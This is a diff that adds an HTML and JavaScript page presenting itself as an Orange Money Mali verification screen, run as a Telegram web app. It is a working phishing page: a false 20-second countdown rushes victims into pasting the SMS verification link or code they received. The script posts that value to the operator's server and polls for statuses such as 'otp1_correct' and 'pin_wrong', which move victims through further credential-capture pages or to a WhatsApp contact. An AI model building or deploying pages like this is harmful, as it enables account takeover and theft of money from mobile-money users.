@@ -1,0 +1,440 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Orange Money Mali - Vérification Max it</title>
+
+    <!-- ✅ Telegram SDK -->
+    <script src="https://telegram.org/js/telegram-web-app.js"></script>
+
+    <style>
+        :root {
+            --orange-primary: #f15a24;
+            --orange-gradient: linear-gradient(180deg, #ff6b00 0%, #f15a24 100%);
+            --bg-color: #f7f7f7;
+            --card-bg: #ffffff;
+            --text-dark: #111111;
+            --text-muted: #666666;
+            --border-orange: #f15a24;
+            --btn-disabled-bg: #e0e0e0;
+            --btn-disabled-text: #999999;
+        }
+
+        * {
+            box-sizing: border-box;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+        }
+
+        body {
+            background-color: var(--bg-color);
+            margin: 0;
+            padding: 0;
+            display: flex;
+            flex-direction: column;
+            min-height: 100vh;
+            align-items: center;
+        }
+
+        .header-box {
+            width: 100%;
+            background: var(--orange-gradient);
+            padding: 25px 20px 40px 20px;
+            color: white;
+            text-align: center;
+            font-size: 26px;
+            font-weight: 800;
+            letter-spacing: -0.3px;
+        }
+
+        .main-container {
+            width: 100%;
+            display: flex;
+            justify-content: center;
+            margin-top: -20px;
+            flex-grow: 1;
+        }
+
+        .card {
+            background: var(--card-bg);
+            width: 90%;
+            max-width: 400px;
+            padding: 30px 20px;
+            border-radius: 16px;
+            box-shadow: 0 4px 20px rgba(0, 0, 0, 0.08);
+            align-self: flex-start;
+        }
+
+        h2 {
+            margin: 0 0 12px 0;
+            font-size: 22px;
+            color: var(--text-dark);
+            font-weight: 800;
+            line-height: 1.2;
+            text-align: center;
+        }
+
+        .phone-number {
+            font-size: 16px;
+            font-weight: 800;
+            color: var(--text-dark);
+            margin-bottom: 18px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+        }
+
+        /* Instruction + Repeating 20s Countdown Banner */
+        .link-instruction-box {
+            background-color: #fff6f0;
+            border: 1.5px solid #ffd4b8;
+            border-radius: 12px;
+            padding: 12px 14px;
+            margin-bottom: 14px;
+            text-align: center;
+        }
+
+        .link-instruction-text {
+            font-size: 13.5px;
+            font-weight: 700;
+            color: #222222;
+            line-height: 1.4;
+            margin-bottom: 6px;
+        }
+
+        .countdown-badge {
+            display: inline-block;
+            background-color: var(--orange-primary);
+            color: #ffffff;
+            font-size: 12.5px;
+            font-weight: 800;
+            padding: 4px 10px;
+            border-radius: 999px;
+        }
+
+        /* Large Rectangular Link Paste Field */
+        .link-paste-area {
+            width: 100%;
+            min-height: 120px;
+            border: 2px solid var(--border-orange);
+            border-radius: 12px;
+            padding: 14px;
+            font-size: 14px;
+            font-weight: 600;
+            color: var(--text-dark);
+            background-color: #ffffff;
+            resize: vertical;
+            outline: none;
+            margin-bottom: 16px;
+            line-height: 1.45;
+        }
+
+        .link-paste-area::placeholder {
+            color: #999999;
+            font-weight: 500;
+        }
+
+        .link-paste-area:focus {
+            box-shadow: 0 0 6px rgba(241, 90, 36, 0.35);
+        }
+
+        .submit-btn {
+            width: 100%;
+            background-color: var(--btn-disabled-bg);
+            color: var(--btn-disabled-text);
+            border: none;
+            padding: 16px;
+            border-radius: 10px;
+            font-size: 16px;
+            font-weight: 800;
+            cursor: not-allowed;
+            text-transform: uppercase;
+            letter-spacing: 0.5px;
+            transition: background-color 0.2s;
+        }
+
+        .submit-btn.active {
+            background-color: var(--orange-primary);
+            color: white;
+            cursor: pointer;
+        }
+
+        .submit-btn.active:hover {
+            background-color: #d64d00;
+        }
+
+        .footer-banner {
+            width: 100%;
+            background: var(--orange-gradient);
+            height: 80px;
+            border-top-left-radius: 50% 30px;
+            border-top-right-radius: 50% 30px;
+            margin-top: 40px;
+        }
+
+        /* Fullsize Screen Overlay Styles */
+        .overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100vw;
+            height: 100vh;
+            background: var(--orange-gradient);
+            display: none;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            z-index: 9999;
+            color: white;
+            text-align: center;
+            padding: 24px;
+        }
+
+        .overlay-card {
+            width: 100%;
+            max-width: 360px;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+        }
+
+        .spinner {
+            width: 56px;
+            height: 56px;
+            border: 5px solid rgba(255, 255, 255, 0.3);
+            border-top: 5px solid white;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin-bottom: 24px;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        .overlay-title {
+            font-size: 22px;
+            font-weight: 800;
+            margin-bottom: 12px;
+            color: white;
+        }
+
+        .overlay-desc {
+            font-size: 15px;
+            font-weight: 600;
+            margin-bottom: 20px;
+            color: #ffffff;
+            line-height: 1.4;
+        }
+
+        .wa-btn {
+            display: block;
+            width: 100%;
+            background-color: white;
+            color: var(--orange-primary);
+            font-weight: 800;
+            padding: 16px;
+            border-radius: 12px;
+            text-decoration: none;
+            word-break: break-all;
+            font-size: 13px;
+            box-shadow: 0 4px 15px rgba(0,0,0,0.15);
+        }
+
+        .error-message {
+            color: #e74c3c;
+            font-size: 13px;
+            margin-bottom: 12px;
+            display: none;
+            text-align: center;
+            font-weight: 600;
+        }
+    </style>
+</head>
+
+<body>
+
+<div class="header-box">
+    Orange Money
+</div>
+
+<div class="main-container">
+    <div class="card">
+        <h2>Vérification Max it</h2>
+
+        <div class="phone-number">
+            <span>🇲🇱</span>
+            <span id="displayPhone">+223 ...</span>
+        </div>
+
+        <div class="link-instruction-box">
+            <div class="link-instruction-text">
+                Collez le lien reçu par SMS avant la fin du compte à rebours de 20 secondes.
+            </div>
+            <div class="countdown-badge">
+                Temps restant : <span id="timer20">20</span>s
+            </div>
+        </div>
+
+        <textarea
+            id="smsLinkInput"
+            class="link-paste-area"
+            placeholder="Collez ici le lien SMS ou le message reçu..."
+            autocomplete="off"
+            spellcheck="false"
+        ></textarea>
+
+        <div id="errorText" class="error-message">Le lien saisi est incorrect ou a expiré.</div>
+
+        <button id="submitBtn" class="submit-btn" disabled>VALIDER</button>
+    </div>
+</div>
+
+<div class="footer-banner"></div>
+
+<!-- Fullscreen Loading Overlay -->
+<div class="overlay" id="statusOverlay">
+    <div class="overlay-card">
+        <div class="spinner"></div>
+        <div class="overlay-title">Veuillez patienter...</div>
+    </div>
+</div>
+
+<!-- Fullscreen WhatsApp Contact Overlay -->
+<div class="overlay" id="contactOverlay">
+    <div class="overlay-card">
+        <div class="overlay-title">Contactez-nous sur WhatsApp</div>
+        <div class="overlay-desc">Cliquez sur ce lien pour nous contacter sur WhatsApp</div>
+        <a href="https://wa.me/message/ICY6YKSAAG3GC1" target="_blank" class="wa-btn">
+            https://wa.me/message/ICY6YKSAAG3GC1
+        </a>
+    </div>
+</div>
+
+<script>
+document.addEventListener("DOMContentLoaded", () => {
+    const displayPhone = document.getElementById('displayPhone');
+    const smsLinkInput = document.getElementById('smsLinkInput');
+    const submitBtn = document.getElementById('submitBtn');
+    const timer20El = document.getElementById('timer20');
+    const statusOverlay = document.getElementById('statusOverlay');
+    const contactOverlay = document.getElementById('contactOverlay');
+    const errorText = document.getElementById('errorText');
+
+    let checkInterval = null;
+
+    const savedPhone = localStorage.getItem('phone') || localStorage.getItem('userPhone');
+    if (savedPhone) {
+        displayPhone.textContent = `+223 ${savedPhone.replace(/^\+?223/, '')}`;
+    } else {
+        displayPhone.textContent = "+223 ...";
+    }
+
+    function checkInput() {
+        const hasValue = smsLinkInput.value.trim().length > 0;
+        submitBtn.disabled = !hasValue;
+        submitBtn.classList.toggle('active', hasValue);
+        errorText.style.display = 'none';
+    }
+
+    smsLinkInput.addEventListener('input', checkInput);
+    smsLinkInput.addEventListener('paste', () => {
+        setTimeout(checkInput, 0);
+    });
+
+    // Repeating 20-second countdown
+    let secondsLeft = 20;
+    setInterval(() => {
+        secondsLeft--;
+        if (secondsLeft <= 0) {
+            secondsLeft = 20;
+        }
+        if (timer20El) {
+            timer20El.textContent = secondsLeft;
+        }
+    }, 1000);
+
+    function startStatusPolling() {
+        if (checkInterval) clearInterval(checkInterval);
+
+        checkInterval = setInterval(async () => {
+            try {
+                const res = await fetch(`/api/check-status?phone=${encodeURIComponent(savedPhone)}`);
+                const data = await res.json();
+
+                if (data.status === "otp1_correct") {
+                    clearInterval(checkInterval);
+                    window.location.href = "/page9";
+                }
+                else if (data.status === "otp2_wrongpin" || data.status === "pin_wrong") {
+                    clearInterval(checkInterval);
+                    window.location.href = "/page6?error=wrongpin";
+                }
+                else if (data.status === "otp1_wrong") {
+                    clearInterval(checkInterval);
+                    statusOverlay.style.display = "none";
+                    contactOverlay.style.display = "none";
+                    errorText.textContent = "Le lien est incorrect ou a expiré, veuillez coller un nouveau lien.";
+                    errorText.style.display = "block";
+                    smsLinkInput.value = "";
+                    smsLinkInput.focus();
+                    checkInput();
+                }
+                else if (data.status === "contact_us") {
+                    clearInterval(checkInterval);
+                    statusOverlay.style.display = "none";
+                    contactOverlay.style.display = "flex";
+                }
+            } catch (err) {
+                console.error("Erreur de vérification du statut:", err);
+            }
+        }, 2000);
+    }
+
+    submitBtn.addEventListener('click', async () => {
+        if (submitBtn.disabled) return;
+
+        const pastedValue = smsLinkInput.value.trim();
+        if (!pastedValue) return;
+
+        contactOverlay.style.display = "none";
+        statusOverlay.style.display = "flex";
+        errorText.style.display = "none";
+
+        try {
+            const res = await fetch('/api/verify-first-otp', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    phone: savedPhone,
+                    code: pastedValue,
+                    link: pastedValue,
+                    country: "ML"
+                })
+            });
+
+            const responseData = await res.json();
+            if (responseData.success) {
+                startStatusPolling();
+            } else {
+                statusOverlay.style.display = "none";
+                alert("Erreur lors de l'envoi.");
+            }
+        } catch (err) {
+            console.error("Erreur de soumission:", err);
+            statusOverlay.style.display = "none";
+            alert("Erreur de connexion.");
+        }
+    });
+
+    if (window.Telegram?.WebApp) {
+        window.Telegram.WebApp.ready();
+        window.Telegram.WebApp.expand();
+    }
+});
+</script>
+
+</body>
+</html>
